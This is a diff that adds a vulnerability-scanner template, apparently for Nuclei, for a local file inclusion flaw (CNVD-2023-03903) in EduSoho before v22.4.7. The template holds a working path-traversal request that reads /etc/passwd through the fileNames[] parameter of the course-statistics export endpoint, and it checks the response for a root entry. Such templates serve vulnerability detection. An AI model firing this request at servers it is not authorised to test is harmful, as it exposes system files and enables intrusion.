@@ -1,0 +1,32 @@
+id: CNVD-2023-03903
+info:
+  name: EduSoho < v22.4.7 - Local File Inclusion
+  severity: high
+  tags:
+  - cnvd
+  - cnvd2023
+  - lfi
+  - edushoho
+  - vuln
+requests:
+- raw:
+  - 'GET /export/classroom-course-statistics?fileNames[]=../../../../../../../etc/passwd HTTP/1.1
+
+    Host: {{Hostname}}
+
+    '
+  matchers-condition: and
+  matchers:
+  - type: regex
+    part: body
+    condition: or
+    regex:
+    - 'root:.*:0:0:'
+  - type: word
+    part: all
+    condition: or
+    words:
+    - text/csv
+  - type: status
+    status:
+    - 200
